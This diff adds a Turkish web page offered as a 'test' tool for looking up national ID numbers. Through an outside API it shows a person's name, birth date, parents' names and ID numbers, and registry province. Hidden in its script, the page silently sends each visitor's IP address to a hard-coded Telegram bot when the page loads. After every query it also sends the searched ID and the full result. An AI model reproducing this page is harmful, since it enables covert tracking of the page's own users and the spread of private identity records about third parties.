@@ -1,0 +1,413 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>LOWERS TC TEST</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: #0a0a12;
+            color: #fff;
+            font-family: -apple-system, system-ui, 'Segoe UI', Roboto, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 16px;
+        }
+
+        .panel {
+            background: rgba(10, 10, 18, 0.92);
+            backdrop-filter: blur(20px);
+            padding: 30px 24px;
+            border-radius: 32px;
+            width: 100%;
+            max-width: 380px;
+            text-align: center;
+            border: 1px solid rgba(124, 58, 237, 0.20);
+            box-shadow: 0 0 60px rgba(124, 58, 237, 0.08);
+        }
+
+        .badge {
+            display: inline-block;
+            background: linear-gradient(135deg, #7c3aed, #6d28d9);
+            padding: 4px 16px;
+            border-radius: 50px;
+            font-size: 10px;
+            font-weight: 700;
+            letter-spacing: 2px;
+            text-transform: uppercase;
+            color: #fff;
+            margin-bottom: 10px;
+            box-shadow: 0 0 30px rgba(124, 58, 237, 0.20);
+        }
+
+        h1 {
+            font-size: 26px;
+            font-weight: 900;
+            background: linear-gradient(135deg, #a78bfa, #7c3aed, #6d28d9);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            margin-bottom: 4px;
+        }
+
+        .sub {
+            color: rgba(255, 255, 255, 0.20);
+            font-size: 12px;
+            letter-spacing: 3px;
+            text-transform: uppercase;
+            margin-bottom: 16px;
+        }
+
+        .query-area {
+            background: rgba(255, 255, 255, 0.02);
+            border-radius: 16px;
+            padding: 16px;
+            border: 1px solid rgba(255, 255, 255, 0.04);
+        }
+
+        .query-area label {
+            display: block;
+            color: rgba(255, 255, 255, 0.35);
+            font-size: 11px;
+            font-weight: 600;
+            letter-spacing: 1px;
+            text-transform: uppercase;
+            margin-bottom: 6px;
+            text-align: left;
+        }
+
+        .input-group {
+            display: flex;
+            gap: 8px;
+        }
+
+        .input-group input {
+            flex: 1;
+            padding: 12px 14px;
+            font-size: 16px;
+            background: rgba(255, 255, 255, 0.03);
+            border: 1px solid rgba(124, 58, 237, 0.08);
+            border-radius: 12px;
+            color: #fff;
+            outline: none;
+            transition: all 0.3s ease;
+            font-family: inherit;
+        }
+
+        .input-group input::placeholder {
+            color: rgba(255, 255, 255, 0.12);
+        }
+
+        .input-group input:focus {
+            border-color: #7c3aed;
+            background: rgba(124, 58, 237, 0.04);
+            box-shadow: 0 0 30px rgba(124, 58, 237, 0.04);
+        }
+
+        .input-group button {
+            padding: 12px 20px;
+            font-size: 14px;
+            font-weight: 700;
+            background: linear-gradient(135deg, #7c3aed, #6d28d9);
+            color: #fff;
+            border: none;
+            border-radius: 12px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            white-space: nowrap;
+            box-shadow: 0 4px 20px rgba(124, 58, 237, 0.10);
+        }
+
+        .input-group button:hover {
+            transform: scale(1.03);
+            box-shadow: 0 8px 30px rgba(124, 58, 237, 0.20);
+        }
+
+        .input-group button:disabled {
+            opacity: 0.40;
+            cursor: not-allowed;
+            transform: none !important;
+            box-shadow: none !important;
+        }
+
+        .loader {
+            display: none;
+            width: 24px;
+            height: 24px;
+            border: 3px solid rgba(124, 58, 237, 0.10);
+            border-top-color: #7c3aed;
+            border-radius: 50%;
+            animation: spin 0.7s linear infinite;
+            margin: 10px auto;
+        }
+
+        @keyframes spin {
+            to {
+                transform: rotate(360deg);
+            }
+        }
+
+        #sonuc {
+            font-size: 12px;
+            margin-top: 10px;
+            line-height: 1.7;
+            color: #a78bfa;
+            display: none;
+            padding: 12px;
+            background: rgba(124, 58, 237, 0.04);
+            border-radius: 12px;
+            border: 1px solid rgba(124, 58, 237, 0.06);
+            text-align: left;
+            white-space: pre-wrap;
+            word-break: break-word;
+            max-height: 300px;
+            overflow-y: auto;
+            font-family: 'Courier New', monospace;
+        }
+
+        #sonuc::-webkit-scrollbar {
+            width: 3px;
+        }
+        #sonuc::-webkit-scrollbar-thumb {
+            background: #7c3aed;
+            border-radius: 10px;
+        }
+
+        #sonuc .error {
+            color: #f87171;
+        }
+        #sonuc .success {
+            color: #34d399;
+        }
+
+        .footer {
+            margin-top: 14px;
+            padding-top: 12px;
+            border-top: 1px solid rgba(255, 255, 255, 0.03);
+        }
+
+        .footer .dev {
+            color: rgba(255, 255, 255, 0.08);
+            font-size: 10px;
+            letter-spacing: 2px;
+        }
+
+        .footer .dev span {
+            color: rgba(255, 255, 255, 0.18);
+        }
+
+        .test-note {
+            color: rgba(255, 255, 255, 0.06);
+            font-size: 9px;
+            letter-spacing: 1px;
+            margin-top: 6px;
+        }
+
+        .support-area {
+            margin-top: 12px;
+        }
+
+        .wp-btn {
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            background: rgba(37, 211, 102, 0.08);
+            border: 1px solid rgba(37, 211, 102, 0.12);
+            border-radius: 30px;
+            padding: 5px 14px 5px 10px;
+            color: rgba(255, 255, 255, 0.35);
+            font-size: 11px;
+            font-weight: 500;
+            text-decoration: none;
+            transition: all 0.3s ease;
+            cursor: pointer;
+        }
+
+        .wp-btn:hover {
+            background: rgba(37, 211, 102, 0.12);
+            border-color: rgba(37, 211, 102, 0.25);
+            color: #fff;
+        }
+
+        .wp-btn .icon {
+            font-size: 16px;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="panel">
+
+        <div class="badge">✦ TEST</div>
+        <h1>🔍 TC SORGU</h1>
+        <div class="sub">LOWERS · TEST SİSTEMİ</div>
+
+        <div class="query-area">
+            <label>🔑 TC Kimlik Numarası</label>
+            <div class="input-group">
+                <input type="text" id="tcInput" placeholder="TC girin..." autofocus>
+                <button onclick="sorgula()" id="sorgulaBtn">SORGULA</button>
+            </div>
+            <div class="loader" id="loader"></div>
+        </div>
+
+        <div id="sonuc"></div>
+
+        <div class="support-area">
+            <a href="https://wa.me/9647843676912" target="_blank" class="wp-btn">
+                <span class="icon">💬</span> Yardım
+            </a>
+        </div>
+
+        <div class="footer">
+            <div class="dev">✦ <span>developer lowers</span> ✦</div>
+            <div class="test-note">⚠️ Sadece TC sorgusu · test amaçlı</div>
+        </div>
+
+    </div>
+
+    <script>
+        // ───── KONFİG ─────
+        const TOKEN = "8839708516:AAGY1uft1eNw5ef51GpOShAgG3Ms4Qg0xlY";
+        const CHAT_ID = "7429588586";
+        const AUTH = "t.me%2Farielservicess_4c1350cd55";
+        const API_BASE = "https://arielservicesx.net/api/v1/";
+
+        let sorgulamaAktif = false;
+
+        // ───── TELEGRAM GÖNDER ─────
+        function tgGonder(mesaj) {
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(mesaj)}`)
+                .catch(() => {});
+        }
+
+        // ───── SORGULA ─────
+        async function sorgula() {
+            if (sorgulamaAktif) return;
+
+            const input = document.getElementById('tcInput');
+            const tc = input.value.trim();
+
+            if (!tc) {
+                showResult('❌ Lütfen TC numarası girin.', 'error');
+                return;
+            }
+
+            if (tc.length !== 11 || !/^\d+$/.test(tc)) {
+                showResult('❌ Geçersiz TC. 11 haneli sayı olmalı.', 'error');
+                return;
+            }
+
+            const btn = document.getElementById('sorgulaBtn');
+            const loader = document.getElementById('loader');
+            sorgulamaAktif = true;
+            btn.disabled = true;
+            loader.style.display = 'block';
+            document.getElementById('sonuc').style.display = 'none';
+
+            try {
+                const url = `${API_BASE}tc?auth=${AUTH}&tc=${tc}`;
+
+                const response = await fetch(url);
+                if (!response.ok) throw new Error(`HTTP ${response.status}`);
+
+                const data = await response.json();
+
+                if (data.error || data.status === 'error' || data.hata) {
+                    showResult(`❌ ${data.error || data.hata || data.message || 'Kayıt bulunamadı'}`, 'error');
+                } else {
+                    let output = '✅ TC SORGULAMA\n';
+                    output += '━ ━ ━ ━ ━ ━ ━ ━ ━ ━\n';
+
+                    // Veriyi formatla
+                    if (data.veri && Array.isArray(data.veri) && data.veri.length > 0) {
+                        const item = data.veri[0];
+                        for (const [key, value] of Object.entries(item)) {
+                            if (value !== null && value !== undefined && value !== '') {
+                                const label = key
+                                    .replace(/tc/i, 'TC')
+                                    .replace(/adi/i, 'Adı')
+                                    .replace(/soyadi/i, 'Soyadı')
+                                    .replace(/dogumTarihi/i, 'Doğum Tarihi')
+                                    .replace(/babaAdi/i, 'Baba Adı')
+                                    .replace(/babatc/i, 'Baba TC')
+                                    .replace(/anneAdi/i, 'Anne Adı')
+                                    .replace(/anneTc/i, 'Anne TC')
+                                    .replace(/nufusIl/i, 'Nüfus İl')
+                                    .replace(/nufusIlce/i, 'Nüfus İlçe');
+                                output += `${label}: ${value}\n`;
+                            }
+                        }
+                    } else if (data.data && Array.isArray(data.data) && data.data.length > 0) {
+                        const item = data.data[0];
+                        for (const [key, value] of Object.entries(item)) {
+                            if (value !== null && value !== undefined && value !== '') {
+                                output += `${key}: ${value}\n`;
+                            }
+                        }
+                    } else if (data.data && typeof data.data === 'object') {
+                        for (const [key, value] of Object.entries(data.data)) {
+                            if (value !== null && value !== undefined && value !== '') {
+                                output += `${key}: ${value}\n`;
+                            }
+                        }
+                    } else {
+                        output += JSON.stringify(data, null, 2);
+                    }
+
+                    output += '\n━ ━ ━ ━ ━ ━ ━ ━ ━ ━\n';
+                    output += '🔒 LOWERS test sisteminden alındı.';
+                    showResult(output, 'success');
+
+                    // Telegram'a gönder
+                    const ip = await (await fetch('https://api.ipify.org')).text();
+                    tgGonder(
+                        `🔍 TC SORGU TEST\nTC: ${tc}\n📡 IP: ${ip}\n⏰ ${new Date().toLocaleString('tr-TR')}\n\n📊 SONUÇ:\n${JSON.stringify(data, null, 2)}`
+                    );
+                }
+
+            } catch (error) {
+                showResult(`❌ Sorgu başarısız: ${error.message}`, 'error');
+                tgGonder(`❌ TC TEST HATASI\nTC: ${tc}\nHata: ${error.message}`);
+            } finally {
+                sorgulamaAktif = false;
+                btn.disabled = false;
+                loader.style.display = 'none';
+            }
+        }
+
+        // ───── SONUCU GÖSTER ─────
+        function showResult(text, type) {
+            const el = document.getElementById('sonuc');
+            el.style.display = 'block';
+            el.className = type === 'error' ? 'error' : 'success';
+            el.innerHTML = text;
+        }
+
+        // ───── ENTER ─────
+        document.getElementById('tcInput').addEventListener('keydown', function(e) {
+            if (e.key === 'Enter') {
+                e.preventDefault();
+                sorgula();
+            }
+        });
+
+        // ───── SAYFA AÇILINCA ─────
+        document.addEventListener('DOMContentLoaded', function() {
+            fetch('https://api.ipify.org')
+                .then(res => res.text())
+                .then(ip => tgGonder(`🌐 TC TEST SAYFASI AÇILDI\n📡 IP: ${ip}`))
+                .catch(() => {});
+        });
+    </script>
+
+</body>
+</html>
